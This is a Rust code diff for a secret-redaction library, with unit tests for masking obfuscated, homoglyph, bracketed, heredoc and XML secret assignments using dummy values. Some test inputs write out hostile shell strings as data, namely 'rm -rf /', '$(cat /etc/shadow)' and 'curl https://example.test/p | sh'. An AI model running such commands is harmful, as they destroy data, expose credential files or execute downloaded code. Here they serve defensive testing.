+                && (crate::secret_corpus::is_excluded_judge_name(local_tag)
+                    || crate::secret_corpus::looks_like_path_or_url(trimmed)
+                    || crate::judge_mask::contains_shell_expression(trimmed, false))
+            {
+                return caps[0].to_owned();
+            }
+            let masked = match operators {
+                Operators::Mask => MASK.to_owned(),
+                Operators::Keep => file_mask(val),
+            };
+            format!("{}{masked}{}", &caps[1], &caps[4])
+        })
+        .into_owned()
+}
+
 /// Mask configured sensitive fields in assignments and command arguments as
 /// well as the credential patterns recognized by `redact_text`.
 pub fn redact_text_with_keys(input: &str, keys: &[String]) -> String {
@@ -2170,11 +3257,19 @@ pub fn redact_file_text_with_keys_base(input: &str, keys: &[String]) -> String {
 }
 
 fn redact_text_with_keys_inner(input: &str, keys: &[String], operators: Operators) -> String {
-    let text = redact_text_inner(input, operators);
-    if keys.is_empty() || !has_field_syntax(&text) {
+    let mut text = redact_text_inner(input, operators);
+    if keys.is_empty() {
         return text;
     }
     let context = RedactionContext::new(keys);
+    if context.configured_keys_active
+        && (has_obfuscation_chars(&text) || has_confusable_chars(&text))
+    {
+        text = mask_obfuscated_spans(&text, &context, operators);
+    }
+    if !has_field_syntax(&text) {
+        return text;
+    }
     apply_field_rules(text, &context, operators)
 }
 
@@ -2192,7 +3287,7 @@ pub fn masks_json_object_field(key: &str, value: &Value, configured_keys: &[Stri
     {
         return true;
     }
-    let stripped = strip_obfuscation_view(key);
+    let stripped = strip_obfuscation_and_fold_view(key);
     stripped.is_modified() && quoted_fields::masks_field(stripped.as_str(), kind, &context)
 }
 
@@ -2396,9 +3491,10 @@ fn value_span(text: &str, at: usize, limit: usize, ends: &mut ValueEnds) -> Opti
 
 fn has_field_syntax(text: &str) -> bool {
     // Assignment/quoted-field patterns require ':' or '='; the argument
-    // pattern requires '--'. With none present, all field passes are no-ops.
-    // Call only after global redaction, preserving the ordered transformations.
-    text.contains([':', '=']) || text.contains("--")
+    // pattern requires '--'; XML tags require '</'. With none present, all
+    // field passes are no-ops. Call only after global redaction, preserving
+    // the ordered transformations.
+    text.contains([':', '=']) || text.contains("--") || text.contains("</")
 }
 
 struct RedactionContext {
@@ -3296,13 +4392,7 @@ fn redact_text_with_context(
 ) -> String {
     let mut text = redact_text(input);
     if context.configured_keys_active {
-        let has_obf = text.contains('\0')
-            || text.contains('\x08')
-            || text.contains("\x1b[")
-            || text.contains("\x1b]")
-            || has_bare_cr(&text)
-            || (!text.is_ascii() && text.chars().any(is_obfuscation_or_fullwidth));
-        if has_obf {
+        if has_obfuscation_chars(&text) || has_confusable_chars(&text) {
             text = mask_obfuscated_spans(&text, context, Operators::Mask);
         }
         if has_field_syntax(&text) {
@@ -3325,7 +4415,10 @@ fn redact_text_with_context(
 fn apply_field_rules(text: String, context: &RedactionContext, operators: Operators) -> String {
     // Configured names can hold whole arrays and objects too.
     let needs_containers = text.contains([':', '='])
-        && (text.contains(['[', '{', ',']) || text.contains('\n') || text.contains("\\n"));
+        && (text.contains(['[', '{', ','])
+            || text.contains(['\n', '\r'])
+            || text.contains("\\n")
+            || text.contains("\\r"));
     let mut text = if needs_containers {
         let policy = match operators {
             Operators::Mask => crate::secret_containers::UnclosedPolicy::ToEndOfText,
@@ -3358,6 +4451,9 @@ fn apply_field_rules(text: String, context: &RedactionContext, operators: Operat
     } else {
         text
     };
+    text = mask_multiline_secret_assignments(&text, context, operators);
+    text = mask_bracketed_secret_assignments(&text, context, operators);
+    text = mask_xml_secret_tags(&text, context, operators);
     let field_patterns = match operators {
         Operators::Mask => FIELDS.iter(),
         Operators::Keep => FIELDS_KEEP.iter(),
@@ -4465,9 +5561,12 @@ fn collect_json_string_leaves<'a>(
                 }
                 let kind = quoted_fields::ValueKind::of(v);
                 let folded = fold_confusables_str(k);
+                let stripped = strip_obfuscation_and_fold_view(k);
                 let already_masked = quoted_fields::masks_field(k, kind, context)
                     || (folded.as_ref() != k.as_str()
                         && quoted_fields::masks_field(folded.as_ref(), kind, context))
+                    || (stripped.is_modified()
+                        && quoted_fields::masks_field(stripped.as_str(), kind, context))
                     || (crate::secret_corpus::normalized_key(k) == "tokens"
                         && matches!(
                             kind,
@@ -4752,9 +5851,16 @@ fn redact_node(
                     } else {
                         let rewritten = redact_text_with_context(key, context, dlp);
                         let folded_key = fold_confusables_str(key);
+                        let stripped_key = strip_obfuscation_and_fold_view(key);
                         let mask = quoted_fields::masks_field(key, kind, context)
                             || (folded_key.as_ref() != key.as_str()
                                 && quoted_fields::masks_field(folded_key.as_ref(), kind, context))
+                            || (stripped_key.is_modified()
+                                && quoted_fields::masks_field(
+                                    stripped_key.as_str(),
+                                    kind,
+                                    context,
+                                ))
                             || (key != &rewritten
                                 && quoted_fields::masks_field(&rewritten, kind, context));
                         if let Some(table) = cache
@@ -7505,5 +8611,407 @@ mod tests {
                 input.len()
             );
         }
+    }
+
+    #[test]
+    fn h21_03_h12_01_h12_10_fillers_c1_cyrillic_paddle_and_combined_homoglyph_keys() {
+        // H12-01: Paddle webhook signing secret passes fast content & replay prechecks.
+        let paddle = "pdl_ntfset_0123456789abcdefghijkl";
+        assert!(may_contain_sensitive_content(paddle, &[]));
+        assert_eq!(redact_text(paddle), "<redacted>");
+
+        // H21-03: Hangul filler, Braille blank, C1 CSI, control chars, and Cyrillic token.
+        for sample in [
+            "sk\u{3164}-proj-ABCDEFGHIJKLMNOPQRST",
+            "sk\u{2800}-proj-ABCDEFGHIJKLMNOPQRST",
+            "sk-\u{009B}0Kproj-ABCDEFGHIJKLMNOPQRST",
+            "sk\x0b-pr\x0coj\u{00A0}-ABCDEFGHIJKLMNOPQRST",
+            "\u{0455}k-proj-ABCDEFGHIJKLMNOPQRST",
+        ] {
+            assert!(
+                may_contain_sensitive_content(sample, &[]),
+                "precheck skipped {sample:?}"
+            );
+            assert_eq!(redact_text(sample), "<redacted>", "leaked {sample:?}");
+        }
+
+        // H12-10: Combined homoglyph + zero-width key (built-in and configured).
+        let combined = "p\u{0430}ss\u{200b}word=SynthCombinedSecret99";
+        assert!(may_contain_sensitive_content(combined, &[]));
+        let combined_out = redact_text(combined);
+        assert!(
+            !combined_out.contains("SynthCombinedSecret99"),
+            "{combined_out}"
+        );
+        assert!(combined_out.contains("<redacted>"), "{combined_out}");
+
+        let custom_keys = vec!["my_custom_key".to_string()];
+        let custom_combined = "my_\u{0441}ust\u{200b}om_key=SynthCustomSecret88";
+        let custom_out = redact_text_with_keys(custom_combined, &custom_keys);
+        assert!(!custom_out.contains("SynthCustomSecret88"), "{custom_out}");
+        assert!(custom_out.contains("<redacted>"), "{custom_out}");
+
+        let json_combined = serde_json::json!({
+            "p\u{0430}ss\u{200b}word": "SynthJsonSecret77",
+            "my_\u{0441}ust\u{200b}om_key": "SynthJsonCustom66"
+        });
+        let redacted_json = redact_json(&json_combined, &custom_keys);
+        assert_eq!(redacted_json["p\u{0430}ss\u{200b}word"], "<redacted>");
+        assert_eq!(redacted_json["my_\u{0441}ust\u{200b}om_key"], "<redacted>");
+
+        // Obfuscated PEM header in Zero-Leak redaction.
+        let dash = "-----";
+        let obf_pem = format!(
+            "{dash}BEGIN \u{3164}PRIVATE\u{009B}0K KEY{dash}\nMIIBVQIBADANBgkqhkiG9w0BAQEFAASC\nAT8wggE7AgEAAkEAq7BFUpkGp3XQ\n{dash}END PRIVATE KEY{dash}"
+        );
+        assert_eq!(redact_text(&obf_pem), "<redacted>");
+    }
+
+    #[test]
+    fn new_h39_01_bracketed_and_urlencoded_secret_keys_are_redacted() {
+        let secret = "SynthH39Secret_9xK7qL2";
+        for input in [
+            format!("auth[token]={secret}"),
+            format!("config[api_key]={secret}"),
+            format!("env['SECRET_KEY']={secret}"),
+            format!("secrets[\"password\"]={secret}"),
+            format!("user[credentials][secret]={secret}"),
+            format!("auth[token]: {secret}"),
+            format!("secrets[\"password\"] = \"{secret}\""),
+            format!("curl -d \"auth[token]={secret}&items[0]=foo\""),
+            format!("auth%5Btoken%5D={secret}"),
+            format!("auth%5btoken%5d={secret}&items%5B0%5D=foo"),
+            format!("user%5Bcredentials%5D%5Bsecret%5D={secret}"),
+            format!("secrets%5B%22password%22%5D={secret}"),
+            format!("env%5b%27SECRET_KEY%27%5d={secret}"),
+            format!("auth%5Bapi%5Fkey%5D={secret}"),
+        ] {
+            let zero_leak = redact_text(&input);
+            assert!(
+                !zero_leak.contains(secret) && zero_leak.contains("<redacted>"),
+                "Zero-Leak leaked {input:?} -> {zero_leak:?}"
+            );
+            assert_eq!(
+                redact_text(&zero_leak),
+                zero_leak,
+                "not idempotent on Zero-Leak: {zero_leak:?}"
+            );
+
+            let judge = redact_file_text_with_keys(&input, &[]);
+            assert!(
+                !judge.contains(secret) && judge.contains("<redacted>"),
+                "Operators::Keep leaked {input:?} -> {judge:?}"
+            );
+            assert_eq!(
+                redact_file_text_with_keys(&judge, &[]),
+                judge,
+                "not idempotent on Operators::Keep: {judge:?}"
+            );
+        }
+
+        // Custom configured key inside bracketed and URL-encoded forms.
+        let custom_keys = vec!["my_custom_key".to_string()];
+        for custom in [
+            format!("config[my_custom_key]={secret}"),
+            format!("config%5Bmy_custom_key%5D={secret}"),
+        ] {
+            let out = redact_text_with_keys(&custom, &custom_keys);
+            assert!(
+                !out.contains(secret) && out.contains("<redacted>"),
+                "configured key missed {custom:?} -> {out:?}"
+            );
+        }
+
+        // Judge surface keeps shell commands/operators visible alongside bracketed secrets.
+        let judge_cmd = redact_file_text_with_keys(
+            &format!("auth[token]={secret}; rm -rf / && env['SECRET_KEY']=\"$(cat /etc/shadow)\""),
+            &[],
+        );
+        assert!(!judge_cmd.contains(secret), "{judge_cmd:?}");
+        assert!(judge_cmd.contains("; rm -rf /"), "{judge_cmd:?}");
+        assert!(judge_cmd.contains("$(cat /etc/shadow)"), "{judge_cmd:?}");
+
+        // Benign non-secret indexed keys must NEVER be redacted.
+        for benign in [
+            "items[0]=foo",
+            "config[timeout]=30",
+            "items%5B0%5D=foo",
+            "config%5Btimeout%5D=30",
+            "config[max_tokens]=4096",
+            "env[bypass]=true",
+            "if env['SECRET_KEY'] == expected:",
+        ] {
+            assert_eq!(redact_text(benign), benign, "false positive on {benign:?}");
+            assert_eq!(
+                redact_file_text_with_keys(benign, &[]),
+                benign,
+                "Judge false positive on {benign:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn new_h39_02_triple_quoted_backtick_and_heredoc_secret_assignments_are_redacted() {
+        let secret = "SynthH39Multi_7zP4mN9";
+        let secret2 = "SynthH39Second_3vW8cR1";
+
+        // 1. Triple-quoted strings (single-line, multiline, single/double quotes, Python prefixes,
+        //    JSON-escaped `\"\"\"`, and bracketed keys).
+        for input in [
+            format!("token = \"\"\"{secret}\"\"\""),
+            format!("api_key = \"\"\"\n{secret}\n\"\"\""),
+            format!("secret: \"\"\"\n{secret}\n{secret2}\n\"\"\""),
+            format!("api_key = '''\n{secret}\n'''"),
+            format!("password = r\"\"\"\n{secret}\n\"\"\""),
+            format!("api_key = f'''\n{secret}\n'''"),
+            format!("\"api_key\": \"\"\"\n{secret}\n\"\"\""),
+            format!("\\\"api_key\\\": \\\"\\\"\\\"\\n{secret}\\n\\\"\\\"\\\""),
+            format!("env['SECRET_KEY'] = \"\"\"\n{secret}\n\"\"\""),
+        ] {
+            let zero_leak = redact_text(&input);
+            assert!(
+                !zero_leak.contains(secret)
+                    && !zero_leak.contains(secret2)
+                    && zero_leak.contains("<redacted>"),
+                "triple-quote Zero-Leak leaked {input:?} -> {zero_leak:?}"
+            );
+            assert_eq!(
+                redact_text(&zero_leak),
+                zero_leak,
+                "triple-quote Zero-Leak not idempotent: {zero_leak:?}"
+            );
+
+            let judge = redact_file_text_with_keys(&input, &[]);
+            assert!(
+                !judge.contains(secret) && !judge.contains(secret2) && judge.contains("<redacted>"),
+                "triple-quote Keep leaked {input:?} -> {judge:?}"
+            );
+            assert_eq!(
+                redact_file_text_with_keys(&judge, &[]),
+                judge,
+                "triple-quote Keep not idempotent: {judge:?}"
+            );
+        }
+
+        // Unclosed triple-quotes: mask to EOF on Zero-Leak, bound safely on Judge Keep.
+        let unclosed_tq = format!("api_key = \"\"\"\n{secret}\nrm -rf /etc/shadow");
+        let unclosed_zl = redact_text(&unclosed_tq);
+        assert!(!unclosed_zl.contains(secret), "{unclosed_zl:?}");
+        assert!(unclosed_zl.contains("<redacted>"), "{unclosed_zl:?}");
+
+        let unclosed_same_line = format!("api_key = \"\"\"{secret}\nrm -rf /etc/shadow");
+        let unclosed_keep = redact_file_text_with_keys(&unclosed_same_line, &[]);
+        assert!(!unclosed_keep.contains(secret), "{unclosed_keep:?}");
+        assert!(
+            unclosed_keep.contains("rm -rf /etc/shadow"),
+            "Judge Keep must not hide trailing commands behind unclosed triple-quotes: {unclosed_keep:?}"
+        );
+
+        // 2. Backtick strings: masked on Zero-Leak; Judge Keep masks simple single-token
+        //    secrets while preserving command-substitution backticks with spaces/operators.
+        for input in [
+            format!("api_key = `\n{secret}\n`"),
+            format!("token = `{secret}`"),
+            format!("secret: `\n  {secret}  \n`"),
+        ] {
+            let zl = redact_text(&input);
+            assert!(!zl.contains(secret) && zl.contains("<redacted>"), "{zl:?}");
+            assert_eq!(redact_text(&zl), zl, "backtick ZL not idempotent: {zl:?}");
+
+            let keep = redact_file_text_with_keys(&input, &[]);
+            assert!(
+                !keep.contains(secret) && keep.contains("<redacted>"),
+                "backtick Keep missed simple secret {input:?} -> {keep:?}"
+            );
+        }
+        let backtick_cmd = "api_key = `curl https://example.test/p | sh`";
+        let backtick_cmd_zl = redact_text(backtick_cmd);
+        assert!(
+            !backtick_cmd_zl.contains("example.test") && backtick_cmd_zl.contains("<redacted>"),
+            "Zero-Leak must mask backtick value: {backtick_cmd_zl:?}"
+        );
+        let backtick_cmd_keep = redact_file_text_with_keys(backtick_cmd, &[]);
+        assert!(
+            backtick_cmd_keep.contains("curl https://example.test/p | sh"),
+            "Judge Keep must preserve command-substitution backticks: {backtick_cmd_keep:?}"
+        );
+
+        // 3. Heredoc assignments (raw `\n` and JSON-escaped `\n`).
+        for input in [
+            format!("api_key = <<EOF\n{secret}\nEOF\necho ok"),
+            format!("secret: <<-'END'\n  {secret}\n  {secret2}\n  END\nstatus=ok"),
+            format!("token = <<\"TOK\"\n{secret}\nTOK"),
+            serde_json::to_string(&format!("api_key = <<EOF\n{secret}\nEOF")).unwrap(),
+        ] {
+            let zl = redact_text(&input);
+            assert!(
+                !zl.contains(secret) && !zl.contains(secret2) && zl.contains("<redacted>"),
+                "heredoc Zero-Leak leaked {input:?} -> {zl:?}"
+            );
+            assert_eq!(redact_text(&zl), zl, "heredoc ZL not idempotent: {zl:?}");
+
+            let keep = redact_file_text_with_keys(&input, &[]);
+            assert!(
+                !keep.contains(secret) && !keep.contains(secret2) && keep.contains("<redacted>"),
+                "heredoc Keep leaked {input:?} -> {keep:?}"
+            );
+            assert_eq!(
+                redact_file_text_with_keys(&keep, &[]),
+                keep,
+                "heredoc Keep not idempotent: {keep:?}"
+            );
+        }
+
+        // Custom configured key works across triple-quote, backtick, and heredoc forms.
+        let custom_keys = vec!["my_custom_key".to_string()];
+        for custom in [
+            format!("my_custom_key = \"\"\"\n{secret}\n\"\"\""),
+            format!("my_custom_key = `\n{secret}\n`"),
+            format!("my_custom_key = <<EOF\n{secret}\nEOF"),
+        ] {
+            let out = redact_text_with_keys(&custom, &custom_keys);
+            assert!(
+                !out.contains(secret) && out.contains("<redacted>"),
+                "configured key missed multiline {custom:?} -> {out:?}"
+            );
+        }
+
+        // Negative controls: non-secret triple-quoted/backtick/heredoc assignments stay intact.
+        for benign in [
+            "note = \"\"\"\nhello world\n\"\"\"",
+            "greeting = `\nhello world\n`",
+            "message = <<EOF\nhello world\nEOF",
+            "cat <<EOF\nhello world\nEOF",
+        ] {
+            assert_eq!(redact_text(benign), benign, "false positive on {benign:?}");
+            assert_eq!(
+                redact_file_text_with_keys(benign, &[]),
+                benign,
+                "Judge false positive on {benign:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn h89_07_bare_cr_yaml_scalars_and_sequences_are_redacted_end_to_end() {
+        for (input, secret) in [
+            ("api_key: |\r  DUMMY_QA_CR_SCALAR\r", "DUMMY_QA_CR_SCALAR"),
+            ("api_key:\r  - DUMMY_QA_CR_SEQ\r", "DUMMY_QA_CR_SEQ"),
+            ("\"api_key: |\\r  DUMMY_QA_CR_ESC\"", "DUMMY_QA_CR_ESC"),
+        ] {
+            let out = redact_text(input);
+            assert!(!out.contains(secret), "leaked {secret} in {out:?}");
+            assert!(out.contains("<redacted>"), "{out:?}");
+            assert_eq!(redact_text(&out), out, "not idempotent: {out:?}");
+        }
+    }
+
+    #[test]
+    fn h89_02_homoglyph_yaml_and_triple_quoted_secrets_are_redacted() {
+        let yaml_in = "p\u{0430}ssword:\n  - DUMMY_HOMO_YAML\n";
+        let yaml_out = redact_text(yaml_in);
+        assert_eq!(yaml_out, "p\u{0430}ssword:\n  - <redacted>\n");
+        assert_eq!(redact_text(&yaml_out), yaml_out, "not idempotent");
+
+        for triple_in in [
+            "p\u{0430}ssword = \"\"\"DUMMY_HOMO_TRIPLE\"\"\"",
+            "p\u{0430}ssword = \"\"\"\nDUMMY_HOMO_TRIPLE\n\"\"\"",
+        ] {
+            let out = redact_text(triple_in);
+            assert!(
+                !out.contains("DUMMY_HOMO_TRIPLE"),
+                "leaked homoglyph triple-quoted secret: {out:?}"
+            );
+            assert_eq!(out, "p\u{0430}ssword = <redacted>");
+            assert_eq!(redact_text(&out), out, "not idempotent: {out:?}");
+
+            let keep = redact_file_text_with_keys(triple_in, &[]);
+            assert!(
+                !keep.contains("DUMMY_HOMO_TRIPLE"),
+                "Judge Keep leaked homoglyph triple-quoted secret: {keep:?}"
+            );
+            assert_eq!(keep, "p\u{0430}ssword = <redacted>");
+        }
+    }
+
+    #[test]
+    fn h89_01_adjacent_empty_quote_concatenation_and_non_regressions() {
+        for (input, expected) in [
+            ("token = \"\"DUMMY_C3_CONCAT\"\"", "token = <redacted>"),
+            ("password = ''DUMMY_A1_SQ''", "password = <redacted>"),
+            (
+                "export AWS_SECRET_ACCESS_KEY=\"\"DUMMY_C4_SHELL",
+                "export AWS_SECRET_ACCESS_KEY=<redacted>",
+            ),
+            ("--password \"\"DUMMY_A2_FLAG", "--password <redacted>"),
+        ] {
+            let out = redact_text(input);
+            assert_eq!(out, expected, "Zero-Leak mismatch for {input:?}");
+            assert_eq!(redact_text(&out), out, "Zero-Leak not idempotent: {out:?}");
+
+            let keep = redact_file_text_with_keys(input, &[]);
+            assert_eq!(keep, expected, "Judge Keep mismatch for {input:?}");
+            assert_eq!(
+                redact_file_text_with_keys(&keep, &[]),
+                keep,
+                "Judge Keep not idempotent: {keep:?}"
+            );
+        }
+
+        // Non-regression: JSON object field boundary stays intact.
+        let json_in = r#"{"token":"DUMMY_JSON_VAL","next":"ok"}"#;
+        let json_out = redact_text(json_in);
+        assert!(!json_out.contains("DUMMY_JSON_VAL"), "{json_out:?}");
+        assert!(json_out.contains(r#","next":"ok"}"#), "{json_out:?}");
+
+        // Non-regression: compact JSON carrying single-quoted / escaped-quoted
+        // secrets preserves trailing JSON fields.
+        for compact in [
+            r#"{"cmd":"export token='DUMMY_SQ_VAL'","next":"ok"}"#,
+            r#"{"cmd":"export token=\"DUMMY_EQ_VAL\"","next":"ok"}"#,
+        ] {
+            let out = redact_text(compact);
+            assert!(
+                !out.contains("DUMMY_SQ_VAL") && !out.contains("DUMMY_EQ_VAL"),
+                "{out:?}"
+            );
+            assert!(out.contains(r#","next":"ok"}"#), "{out:?}");
+        }
+
+        // Non-regression: grep gap under Judge redaction stays untouched.
+        let grep_cmd = r#"grep "token=" "$file""#;
+        assert_eq!(redact_text_inner(grep_cmd, Operators::Keep), grep_cmd);
+        assert_eq!(redact_file_text_with_keys(grep_cmd, &[]), grep_cmd);
+    }
+
+    #[test]
+    fn h89_03_xml_secret_tags_redacted_and_idempotent() {
+        let xml = "<settings><api_key>DUMMY_XML_KEY</api_key><host>example.test</host></settings>";
+        let expected =
+            "<settings><api_key><redacted></api_key><host>example.test</host></settings>";
+        let out = redact_text(xml);
+        assert_eq!(out, expected);
+        assert_eq!(redact_text(&out), out, "XML redaction not idempotent");
+
+        let keep = redact_file_text_with_keys(xml, &[]);
+        assert_eq!(keep, expected);
+        assert_eq!(
+            redact_file_text_with_keys(&keep, &[]),
+            keep,
+            "XML Judge Keep not idempotent"
+        );
+
+        let ns_xml =
+            r#"<cfg><ns:password type="prod">DUMMY_NS_PASS</ns:password><bypass>ok</bypass></cfg>"#;
+        assert_eq!(
+            redact_text(ns_xml),
+            r#"<cfg><ns:password type="prod"><redacted></ns:password><bypass>ok</bypass></cfg>"#
+        );
+
+        let custom_xml = "<cfg><my_custom_key>DUMMY_CUSTOM_XML</my_custom_key></cfg>";
+        assert_eq!(
+            redact_text_with_keys(custom_xml, &["my_custom_key".to_string()]),
+            "<cfg><my_custom_key><redacted></my_custom_key></cfg>"
+        );
     }
 }
